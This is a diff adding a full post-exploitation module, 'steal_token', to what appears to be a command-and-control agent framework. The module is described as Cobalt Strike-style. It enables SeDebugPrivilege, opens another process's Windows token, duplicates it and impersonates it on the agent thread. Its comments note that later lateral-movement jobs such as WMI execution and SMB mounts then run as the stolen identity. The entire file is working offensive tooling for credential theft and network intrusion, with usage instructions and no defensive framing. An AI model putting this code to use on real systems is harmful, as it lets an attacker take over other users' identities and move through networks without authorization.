@@ -1,0 +1,273 @@
+# steal_token.cube - open another process's token, duplicate it and
+# impersonate it on the agent thread (Cobalt Strike steal_token / incognito
+# style), zero fork, pure FFI.
+#
+#   SeDebugPrivilege    (enable via AdjustTokenPrivileges - needed for
+#                        processes of other users; a filtered token fails
+#                        with OpenProcess err 5)
+#   OpenProcess(pid) -> OpenProcessToken -> GetTokenInformation(TokenUser)
+#   ConvertSidToStringSidA + LookupAccountSidA  (display the stolen identity)
+#   DuplicateToken(SecurityImpersonation) -> SetThreadToken(NULL, dup)
+#
+# The impersonation persists on the agent job thread (like make_token):
+# every later job running without explicit credentials (lat.wmi_exec with
+# host= only, smb_mount with user=-, ...) negotiates as the stolen identity.
+# `steal_token revert` drops it; find PIDs with `ops.ps`.
+#
+# usage:
+#   runbc tok.steal_token 1234
+#   runbc tok.steal_token self          (duplicates this agent's own token)
+#   runbc tok.steal_token revert
+#
+# META name: steal_token
+# META desc: duplicate a process token and impersonate it on the thread (SeDebug enabled, persists until revert)
+# META platform: windows
+# META pack: tok
+# META arg: pid "process id to steal the token from ('self' = this agent, 'revert' = drop impersonation)" required
+
+#import types
+
+lib("advapi32.dll")
+extern("int OpenProcessToken(void* process, unsigned long access, void** token)")
+extern("int GetTokenInformation(void* token, unsigned long cls, void* buf, unsigned long len, unsigned long* retLen)")
+extern("int ConvertSidToStringSidA(void* sid, void** strPtr)")
+extern("int LookupAccountSidA(void* sys, void* sid, void* name, unsigned long* cchName, void* dom, unsigned long* cchDom, int* use)")
+extern("int DuplicateToken(void* token, int level, void** dup)")
+extern("int AdjustTokenPrivileges(void* token, int disableAll, void* newst, unsigned long len, void* prev, unsigned long* prevLen)")
+extern("int LookupPrivilegeValueA(const char* sys, const char* name, void* luid)")
+extern("int SetThreadToken(void* thread, void* token)")
+extern("int RevertToSelf()")
+lib("kernel32.dll")
+extern("void* OpenProcess(unsigned long access, int inherit, unsigned long pid)")
+extern("unsigned long GetCurrentProcessId()")
+extern("int CloseHandle(void* h)")
+extern("int lstrlenA(const char* s)")
+extern("void RtlMoveMemory(void* dst, void* src, unsigned long n)")
+lib("secur32.dll")
+extern("int GetUserNameExW(int fmt, void* nameBuf, unsigned long* bufLen)")
+
+PROCESS_QUERY_INFORMATION = 0x0400
+TOKEN_QUERY = 0x0008
+TOKEN_ADJUST_PRIVILEGES = 0x0020
+TOKEN_DUPLICATE = 0x0002
+TOKEN_IMPERSONATE = 0x0004
+TOKEN_QUERY_DUP_IMP = 0x000E       # TOKEN_QUERY|DUPLICATE|IMPERSONATE (no BitOr op)
+SE_PRIVILEGE_ENABLED = 0x00000002
+SecurityImpersonation = 2
+NAME_SAM_COMPATIBLE = 2
+
+# shared scratch (top-level: job-lifetime globals)
+st_luid = mem.new(8)        # LUID for SeDebugPrivilege
+st_tp = mem.new(24)         # TOKEN_PRIVILEGES
+st_out_tok = mem.new(8)
+st_out_len = mem.new(8)
+st_out_strp = mem.new(8)
+st_out_use = mem.new(8)
+st_tibuf = mem.new(1024)    # TOKEN_USER buffer
+st_sidbuf = mem.new(256)    # sid string staging
+st_nameb = mem.new(256)
+st_domb = mem.new(256)
+st_name_len = mem.new(8)
+st_dom_len = mem.new(8)
+st_userw = mem.new(1024)
+st_sid_s = ""              # sid string of the last _st_sid_of() call
+st_acct = ""               # DOMAIN\\user of the last _st_sid_of() call
+
+
+def _st_stripz(sz_s):
+    # cut the string at the first NUL byte (defensive vs len-vs-incl-NUL apis)
+    sz_b = enc.utf8_bytes(sz_s)
+    sz_h = mem.new(bytes.len(sz_b) + 1)
+    mem.write(sz_h, 0, sz_b)
+    mem.set_le(sz_h, bytes.len(sz_b), 1, 0)
+    sz_z = mem.find_byte(sz_h, 0, 0)
+    if sz_z < 0:
+        sz_z = bytes.len(sz_b)
+    return enc.utf8_to_str(bytes.slice(sz_b, 0, sz_z))
+
+
+def _st_current_user():
+    mem.set_le(st_out_len, 0, 8, 512)
+    gu_r = GetUserNameExW(NAME_SAM_COMPATIBLE, mem.ptr(st_userw), mem.ptr(st_out_len))
+    if istype(gu_r, types.INT):
+        if gu_r != 0:
+            n_chars = mem.get_le(st_out_len, 0, 8)
+            if n_chars > 512:
+                n_chars = 512
+            return enc.utf16lez_to_str(mem.read(st_userw, 0, n_chars * 2))
+    return "(unknown)"
+
+
+def _st_enable_sedebug():
+    # enable SeDebugPrivilege on our own process token (best effort)
+    my_pid = GetCurrentProcessId()
+    hp = OpenProcess(PROCESS_QUERY_INFORMATION, 0, my_pid)
+    if istype(hp, types.INT):
+        if hp == 0:
+            return -1
+    else:
+        return -1
+    mem.set_le(st_out_tok, 0, 8, 0)
+    ot = OpenProcessToken(hp, 0x28, mem.ptr(st_out_tok))
+    if istype(ot, types.INT):
+        if ot == 0:
+            CloseHandle(hp)
+            return -1
+    else:
+        CloseHandle(hp)
+        return -1
+    my_tok = mem.get_le(st_out_tok, 0, 8)
+    lp = LookupPrivilegeValueA(0, "SeDebugPrivilege", mem.ptr(st_luid))
+    if istype(lp, types.INT):
+        if lp == 0:
+            print("[steal_token] SeDebugPrivilege not present on this token")
+    # TOKEN_PRIVILEGES { count=1; LUID; attributes=ENABLED }
+    mem.set_le(st_tp, 0, 4, 1)
+    RtlMoveMemory(mem.ptr(st_tp) + 8, mem.ptr(st_luid), 8)
+    mem.set_le(st_tp, 16, 4, SE_PRIVILEGE_ENABLED)
+    at = AdjustTokenPrivileges(my_tok, 0, mem.ptr(st_tp), 0, 0, 0)
+    db = 1
+    if istype(at, types.INT):
+        if at == 0:
+            db = 0
+    CloseHandle(hp)
+    CloseHandle(my_tok)
+    return db
+
+
+def _st_sid_of(h_tok):
+    # TOKEN_USER -> sets globals st_sid_s ("S-1-5-...") and st_acct (DOMAIN\\user)
+    mem.set_le(st_out_len, 0, 8, 1024)
+    gi = GetTokenInformation(h_tok, 1, mem.ptr(st_tibuf), 1024, mem.ptr(st_out_len))
+    if istype(gi, types.INT):
+        if gi == 0:
+            return -1
+    else:
+        return -1
+    psid = mem.get_le(st_tibuf, 0, 8)
+    mem.set_le(st_out_strp, 0, 8, 0)
+    cv = ConvertSidToStringSidA(psid, mem.ptr(st_out_strp))
+    if istype(cv, types.INT):
+        if cv != 0:
+            sp = mem.get_le(st_out_strp, 0, 8)
+            if sp != 0:
+                n = lstrlenA(sp)
+                if istype(n, types.INT):
+                    if n > 250:
+                        n = 250
+                    RtlMoveMemory(mem.ptr(st_sidbuf), sp, n + 1)
+                    st_sid_s = enc.utf8_to_str(mem.read(st_sidbuf, 0, n))
+    # account\domain
+    mem.set_le(st_name_len, 0, 8, 128)
+    mem.set_le(st_dom_len, 0, 8, 128)
+    la = LookupAccountSidA(0, psid, mem.ptr(st_nameb), mem.ptr(st_name_len),
+                           mem.ptr(st_domb), mem.ptr(st_dom_len), mem.ptr(st_out_use))
+    if istype(la, types.INT):
+        if la != 0:
+            nl = mem.get_le(st_name_len, 0, 8)
+            dl = mem.get_le(st_dom_len, 0, 8)
+            if nl > 128:
+                nl = 128
+            if dl > 128:
+                dl = 128
+            nm = enc.utf8_to_str(mem.read(st_nameb, 0, nl))
+            dm = enc.utf8_to_str(mem.read(st_domb, 0, dl))
+            nm = _st_stripz(nm)
+            dm = _st_stripz(dm)
+            if dm == "":
+                st_acct = nm
+            else:
+                st_acct = dm + "\\" + nm
+    return 0
+
+
+def main():
+    config.set("POLY", "FFI", 1)
+    if sys.platform() != "windows":
+        print("[steal_token] windows-only module")
+        return 1
+    if args.count() < 1:
+        print("usage: steal_token <pid|self>   |   steal_token revert")
+        return 1
+    p_arg = args.get(0)
+
+    if p_arg == "revert":
+        rv = RevertToSelf()
+        if istype(rv, types.INT):
+            if rv != 0:
+                print("[steal_token] reverted, context: " + _st_current_user())
+                print("___JSON___{\"type\":\"token\",\"action\":\"revert\",\"ok\":1}")
+                return 0
+        print("[steal_token] RevertToSelf failed")
+        return 1
+
+    p_pid = 0
+    if p_arg == "self":
+        p_pid = GetCurrentProcessId()
+    else:
+        p_pid = args.get_int(0, 0)
+    if p_pid <= 0:
+        print("[steal_token] bad pid: " + p_arg)
+        return 1
+
+    dbg = _st_enable_sedebug()
+    if dbg == 1:
+        print("[steal_token] SeDebugPrivilege enabled")
+    else:
+        print("[steal_token] SeDebugPrivilege NOT enabled (stealing other")
+        print("[steal_token] users' processes will fail with err 5)")
+
+    hp = OpenProcess(PROCESS_QUERY_INFORMATION, 0, p_pid)
+    if istype(hp, types.INT):
+        if hp == 0:
+            print("[steal_token] OpenProcess(" + str(p_pid) + ") failed, GetLastError="
+                  + str(ffi.last_err()))
+            return 1
+    else:
+        print("[steal_token] FFI fault on OpenProcess")
+        return 1
+    mem.set_le(st_out_tok, 0, 8, 0)
+    ot = OpenProcessToken(hp, TOKEN_QUERY_DUP_IMP,
+                          mem.ptr(st_out_tok))
+    CloseHandle(hp)
+    if istype(ot, types.INT):
+        if ot == 0:
+            print("[steal_token] OpenProcessToken failed, GetLastError=" + str(ffi.last_err()))
+            return 1
+    else:
+        print("[steal_token] FFI fault on OpenProcessToken")
+        return 1
+    h_tok = mem.get_le(st_out_tok, 0, 8)
+
+    _st_sid_of(h_tok)
+    print("[steal_token] target pid " + str(p_pid) + " token: " + st_acct
+          + " (" + st_sid_s + ")")
+
+    mem.set_le(st_out_tok, 0, 8, 0)
+    dt = DuplicateToken(h_tok, SecurityImpersonation, mem.ptr(st_out_tok))
+    if istype(dt, types.INT):
+        if dt == 0:
+            print("[steal_token] DuplicateToken failed, GetLastError=" + str(ffi.last_err()))
+            return 1
+    else:
+        print("[steal_token] FFI fault on DuplicateToken")
+        return 1
+    h_dup = mem.get_le(st_out_tok, 0, 8)
+
+    stt = SetThreadToken(0, h_dup)
+    if istype(stt, types.INT):
+        if stt == 0:
+            print("[steal_token] SetThreadToken failed, GetLastError=" + str(ffi.last_err()))
+            return 1
+    else:
+        print("[steal_token] FFI fault on SetThreadToken")
+        return 1
+
+    print("[steal_token] thread context is now: " + _st_current_user())
+    print("[steal_token] jobs without explicit creds now negotiate as this")
+    print("[steal_token] identity; revert with: runbc tok.steal_token revert")
+    print("___JSON___{\"type\":\"token\",\"action\":\"steal\",\"pid\":"
+          + str(p_pid) + ",\"account\":\"" + st_acct + "\",\"sid\":\"" + st_sid_s + "\",\"ok\":1}")
+    return 0
+
+main()
